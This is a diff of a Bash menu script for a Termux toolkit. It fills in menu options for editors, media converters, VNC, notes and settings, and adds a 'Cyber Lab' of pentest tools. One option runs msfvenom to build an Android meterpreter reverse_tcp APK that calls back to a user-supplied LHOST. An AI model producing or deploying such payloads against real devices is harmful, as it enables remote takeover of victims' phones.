@@ -75,20 +75,49 @@ show_cyberlab() {
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     echo -e "${WHITE}              CYBER LAB                      ${NC}"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
-    echo " 1) OSINT Toolkit"
+    echo " 1) OSINT Toolkit (Full Suite)"
     echo " 2) Network Scanner (Nmap)"
     echo " 3) Exploit Tools (SQLMap)"
-    echo " 4) Hash Tools (John - if installed)"
-    echo " 5) Payload Generator"
+    echo " 4) Hash Tools (Hashcat/John)"
+    echo " 5) Payload Generator (MSFVenom)"
+    echo " 6) Subdomain Discovery (Subfinder)"
     echo " 0) Back to Main Menu"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     read -p "Select option: " sub_opt
     case $sub_opt in
         1) bash ~/KDCN37K/Scripts/osint-center.sh ;;
         2) nmap -sV scanme.nmap.org ;;
-        3) sqlmap -h ;;
-        4) echo "John the Ripper removed. Use hashcat instead." ;;
-        5) echo "Payload generator coming soon." ;;
+        3) cd ~/KDCN37K/Tools/sqlmap && python sqlmap.py -h ;;
+        4) 
+            if command -v hashcat &>/dev/null; then
+                hashcat --help | head -20
+            elif command -v john &>/dev/null; then
+                john --help | head -20
+            else
+                echo "❌ No hash tool found. Install: pkg install hashcat"
+            fi
+            ;;
+        5)
+            if command -v msfvenom &>/dev/null; then
+                echo "📦 MSFVenom Payload Generator"
+                read -p "LHOST (your IP): " lhost
+                read -p "LPORT (e.g., 4444): " lport
+                msfvenom -p android/meterpreter/reverse_tcp LHOST=$lhost LPORT=$lport -o ~/KDCN37K/Assets/APKs/payload.apk
+                echo "✅ Payload saved to ~/KDCN37K/Assets/APKs/payload.apk"
+            else
+                echo "❌ MSFVenom not installed. Run: ~/KDCN37K/Tools/Termux/msf_install.sh"
+            fi
+            ;;
+        6) 
+            if command -v subfinder &>/dev/null; then
+                read -p "Enter domain (e.g., example.com): " domain
+                echo "🔍 Scanning $domain..."
+                subfinder -d "$domain" -o ~/KDCN37K/Reports/subfinder_$(date +%Y%m%d_%H%M%S).txt
+                echo "✅ Results saved to ~/KDCN37K/Reports/"
+            else
+                echo "❌ Install subfinder: go install -v github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest"
+            fi
+            ;;
         0) return ;;
         *) echo "Invalid option." ;;
     esac
@@ -193,8 +222,8 @@ show_desktop() {
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     echo " 1) Start Desktop (VNC)"
     echo " 2) Install Desktop"
-    echo " 3) Config Desktop"
-    echo " 4) Themes"
+    echo " 3) Configure VNC (edit xstartup)"
+    echo " 4) VNC Themes (edit config)"
     echo " 5) Stop Desktop"
     echo " 0) Back to Main Menu"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
@@ -202,8 +231,16 @@ show_desktop() {
     case $sub_opt in
         1) bash ~/KDCN37K/Scripts/start-vnc.sh ;;
         2) pkg install x11-repo && pkg install tigervnc ;;
-        3) echo "Configuring VNC..." ;;
-        4) echo "Theme selection coming soon." ;;
+        3) 
+            echo "⚙️ Editing VNC xstartup"
+            mkdir -p ~/.vnc
+            nano ~/.vnc/xstartup
+            ;;
+        4) 
+            echo "🎨 VNC Theme Switcher"
+            echo "Edit: ~/KDCN37K/Theme/config/theme.conf"
+            nano ~/KDCN37K/Theme/config/theme.conf
+            ;;
         5) bash ~/KDCN37K/Scripts/stop-vnc.sh ;;
         0) return ;;
         *) echo "Invalid option." ;;
@@ -218,44 +255,84 @@ show_tools() {
     echo -e "${WHITE}              TOOLS                         ${NC}"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     echo " 1) Text Editor (Nano)"
-    echo " 2) File Manager"
-    echo " 3) PDF Tools"
-    echo " 4) Image Tools"
-    echo " 5) Converter"
+    echo " 2) File Manager (Midnight Commander)"
+    echo " 3) PDF Tools (qpdf)"
+    echo " 4) Image Tools (ImageMagick)"
+    echo " 5) Video/Audio Converter (FFmpeg)"
     echo " 6) Subfinder (Subdomain Discovery)"
     echo " 7) Mr. Crawley (Website Crawler)"
     echo " 8) YTConverter (YouTube Downloader)"
+    echo " 9) GhostTrack (OSINT)"
     echo " 0) Back to Main Menu"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     read -p "Select option: " sub_opt
     case $sub_opt in
         1) nano ;;
         2) mc ;;
-        3) echo "PDF tools coming soon." ;;
-        4) convert --version ;;
-        5) echo "Converter tools coming soon." ;;
-        6) echo "🔍 Subfinder Subdomain Discovery"
-    read -p "Enter domain (e.g., example.com): " domain
-    echo "Scanning $domain..."
-    subfinder -d "$domain" -o ~/KDCN37K/Reports/subfinder_$(date +%Y%m%d_%H%M%S).txt
-    echo "✅ Results saved to ~/KDCN37K/Reports/subfinder_*.txt"
-    read -p "Press Enter to continue..."
-    ;;
-        7)
-    echo "🕷️ Mr. Crawley Website Crawler"
-    read -p "Enter target URL (e.g., https://example.com): " url
-    cd ~/KDCN37K/Tools/OSINT/mr_crawley
-    python crawley.py -u "$url" -o ~/KDCN37K/Reports/crawley_$(date +%Y%m%d_%H%M%S).txt
-    echo "✅ Results saved to ~/KDCN37K/Reports/crawley_*.txt"
-    read -p "Press Enter to continue..."
-     ;;
+        3) 
+            if command -v qpdf &>/dev/null; then
+                qpdf --version
+                echo "Usage: qpdf --help"
+            else
+                echo "❌ Install qpdf: pkg install qpdf"
+            fi
+            ;;
+        4) 
+            if command -v convert &>/dev/null; then
+                convert --version
+                echo "Convert: convert input.jpg output.png"
+            else
+                echo "❌ Install ImageMagick: pkg install imagemagick"
+            fi
+            ;;
+        5) 
+            if command -v ffmpeg &>/dev/null; then
+                ffmpeg -version | head -5
+                echo "Convert: ffmpeg -i input.mp4 output.avi"
+            else
+                echo "❌ Install ffmpeg: pkg install ffmpeg"
+            fi
+            ;;
+        6) 
+            if command -v subfinder &>/dev/null; then
+                read -p "Enter domain: " domain
+                subfinder -d "$domain" -o ~/KDCN37K/Reports/subfinder_$(date +%Y%m%d_%H%M%S).txt
+                echo "✅ Results saved to ~/KDCN37K/Reports/"
+            else
+                echo "❌ Subfinder not installed"
+            fi
+            ;;
+        7) 
+            echo "🕷️ Mr. Crawley Website Crawler"
+            if [ -f ~/KDCN37K/Tools/OSINT/mr_crawley/crawley.py ]; then
+                read -p "Enter target URL (e.g., https://example.com): " url
+                cd ~/KDCN37K/Tools/OSINT/mr_crawley
+                python crawley.py -u "$url" -o ~/KDCN37K/Reports/MrCrawley/crawley_$(date +%Y%m%d_%H%M%S).txt
+                echo "✅ Results saved to ~/KDCN37K/Reports/MrCrawley/"
+            else
+                echo "❌ Mr. Crawley not found at ~/KDCN37K/Tools/OSINT/mr_crawley/"
+            fi
+            ;;
         8)
-    echo "🎥 YTConverter – YouTube Downloader"
-    cd ~/KDCN37K/Tools/ytconverter/standalone
-    python ytconverter.py
-    read -p "Press Enter to continue..."
-    ;;
-    0) return ;;
+            echo "🎥 YTConverter – YouTube Downloader"
+            if [ -f ~/KDCN37K/Tools/ytconverter/standalone/ytconverter.py ]; then
+                cd ~/KDCN37K/Tools/ytconverter/standalone
+                python ytconverter.py
+            else
+                echo "❌ YTConverter not found at ~/KDCN37K/Tools/ytconverter/"
+            fi
+            ;;
+        9)
+            echo "👻 GhostTrack OSINT Tool"
+            if [ -d ~/KDCN37K/Tools/OSINT/GhostTrack ]; then
+                cd ~/KDCN37K/Tools/OSINT/GhostTrack
+                echo "Run: python ghosttrack.py"
+                ls -la
+            else
+                echo "❌ GhostTrack not found at ~/KDCN37K/Tools/OSINT/GhostTrack/"
+            fi
+            ;;
+        0) return ;;
         *) echo "Invalid option." ;;
     esac
     read -p "Press Enter to continue..."
@@ -294,19 +371,31 @@ show_automation() {
     echo -e "${WHITE}           AUTOMATION                       ${NC}"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     echo " 1) Task Scheduler (Cron)"
-    echo " 2) Auto Backup"
+    echo " 2) Auto Backup (Google Drive)"
     echo " 3) Script Creator"
-    echo " 4) Cron Jobs"
-    echo " 5) Workflow Manager"
+    echo " 4) View Cron Jobs"
+    echo " 5) Workflow Manager (Daily Summary)"
     echo " 0) Back to Main Menu"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     read -p "Select option: " sub_opt
     case $sub_opt in
         1) crontab -e ;;
-        2) bash ~/KDCN37K/Scripts/backup.sh ;;
-        3) read -p "Script name: " sname; touch ~/KDCN37K/Scripts/$sname.sh; chmod +x ~/KDCN37K/Scripts/$sname.sh ;;
+        2) bash ~/KDCN37K/Backups/backup.sh ;;
+        3) 
+            read -p "Script name: " sname
+            touch ~/KDCN37K/Scripts/$sname.sh
+            chmod +x ~/KDCN37K/Scripts/$sname.sh
+            echo "#!/bin/bash" > ~/KDCN37K/Scripts/$sname.sh
+            echo "✅ Script created at ~/KDCN37K/Scripts/$sname.sh"
+            ;;
         4) crontab -l ;;
-        5) echo "Workflow manager coming soon." ;;
+        5) 
+            if [ -f ~/KDCN37K/AI/Workflows/daily_summary.sh ]; then
+                bash ~/KDCN37K/AI/Workflows/daily_summary.sh
+            else
+                echo "📋 Create daily summary script at ~/KDCN37K/AI/Workflows/daily_summary.sh"
+            fi
+            ;;
         0) return ;;
         *) echo "Invalid option." ;;
     esac
@@ -319,20 +408,39 @@ show_security() {
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     echo -e "${WHITE}           SECURITY                         ${NC}"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
-    echo " 1) SSH Manager"
-    echo " 2) GPG Manager"
-    echo " 3) Password Vault"
-    echo " 4) Firewall Check"
-    echo " 5) File Integrity"
+    echo " 1) SSH Manager (Test GitHub)"
+    echo " 2) GPG Manager (List Keys)"
+    echo " 3) Password Vault (Pass)"
+    echo " 4) Firewall Check (IPTables)"
+    echo " 5) File Integrity Checker"
     echo " 0) Back to Main Menu"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     read -p "Select option: " sub_opt
     case $sub_opt in
         1) ssh -T git@github.com ;;
         2) gpg --list-keys ;;
-        3) echo "Password vault coming soon." ;;
-        4) iptables -L ;;
-        5) echo "File integrity coming soon." ;;
+        3) 
+            if command -v pass &>/dev/null; then
+                echo "🔐 Password Store"
+                pass list
+            else
+                echo "❌ Pass not installed. Install: pkg install pass"
+                echo "Initialize: pass init your-gpg-key-id"
+            fi
+            ;;
+        4) 
+            if command -v iptables &>/dev/null; then
+                iptables -L -n
+            else
+                echo "⚠️  IPTables not available (Termux limitation)"
+            fi
+            ;;
+        5) 
+            echo "🔒 File Integrity Check"
+            mkdir -p ~/KDCN37K/Reports
+            find ~/KDCN37K -type f -exec sha256sum {} \; > ~/KDCN37K/Reports/integrity_$(date +%Y%m%d_%H%M%S).txt
+            echo "✅ Integrity hash saved to ~/KDCN37K/Reports/integrity_*.txt"
+            ;;
         0) return ;;
         *) echo "Invalid option." ;;
     esac
@@ -436,7 +544,7 @@ show_ai() {
         5)
             echo "🔌 API Tools"
             echo "Current API keys (hidden):"
-            if [ -f ~/KDCN37K/AI/Configs/api_keys.env ]; then
+              if [ -f ~/KDCN37K/AI/Configs/api_keys.env ]; then
                 echo "✅ API config file exists at ~/KDCN37K/AI/Configs/api_keys.env"
                 echo "You can edit it to add your Groq/OpenAI/Ollama keys."
             else
@@ -465,19 +573,23 @@ show_notes() {
     echo -e "${WHITE}           NOTES & DOCS                    ${NC}"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     echo " 1) Create Note"
-    echo " 2) View Notes"
-    echo " 3) Docs Manager"
+    echo " 2) View Notes (list)"
+    echo " 3) Docs Manager (Contracts)"
     echo " 4) Templates"
-    echo " 5) Snippets"
+    echo " 5) Code Snippets"
     echo " 0) Back to Main Menu"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     read -p "Select option: " sub_opt
     case $sub_opt in
-        1) read -p "Note name: " n; nano ~/KDCN37K/Docs/$n.txt ;;
-        2) ls ~/KDCN37K/Docs/ ;;
-        3) echo "Docs Manager coming soon." ;;
-        4) echo "Templates coming soon." ;;
-        5) echo "Snippets coming soon." ;;
+        1) 
+            read -p "Note name: " n
+            mkdir -p ~/KDCN37K/Notes
+            nano ~/KDCN37K/Notes/$n.txt
+            ;;
+        2) ls -la ~/KDCN37K/Notes/ ;;
+        3) ls -la ~/KDCN37K/Docs/Contracts/ ;;
+        4) ls -la ~/KDCN37K/Templates/ ;;
+        5) ls -la ~/KDCN37K/Projects/ ;;
         0) return ;;
         *) echo "Invalid option." ;;
     esac
@@ -491,20 +603,23 @@ show_settings() {
     echo -e "${WHITE}           SETTINGS                        ${NC}"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     echo " 1) Termux Settings"
-    echo " 2) Shell Settings"
+    echo " 2) Shell Settings (zshrc)"
     echo " 3) Aliases Manager"
-    echo " 4) Appearance"
-    echo " 5) Preferences"
-    echo " 6) Disk Cleanup (dc)"
+    echo " 4) Appearance (Theme)"
+    echo " 5) Preferences (Config)"
+    echo " 6) Disk Cleanup (clean.sh)"
     echo " 0) Back to Main Menu"
     echo -e "${CYAN}═══════════════════════════════════════════════${NC}"
     read -p "Select option: " sub_opt
     case $sub_opt in
         1) termux-info ;;
-        2) nano ~/.bashrc ;;
-        3) nano ~/.bashrc ;;
+        2) nano ~/.zshrc ;;
+        3) nano ~/KDCN37K/Configs/aliases.sh ;;
         4) bash ~/KDCN37K/Theme/kdcn-theme.sh ;;
-        5) echo "Preferences coming soon." ;;
+        5) 
+            mkdir -p ~/KDCN37K/Configs
+            nano ~/KDCN37K/Configs/prefs.conf
+            ;;
         6) bash ~/KDCN37K/Scripts/cleanup.sh ;;
         0) return ;;
         *) echo "Invalid option." ;;
@@ -572,4 +687,3 @@ while true; do
         *) echo "Invalid option."; read -p "Press Enter to continue..." ;;
     esac
 done
-
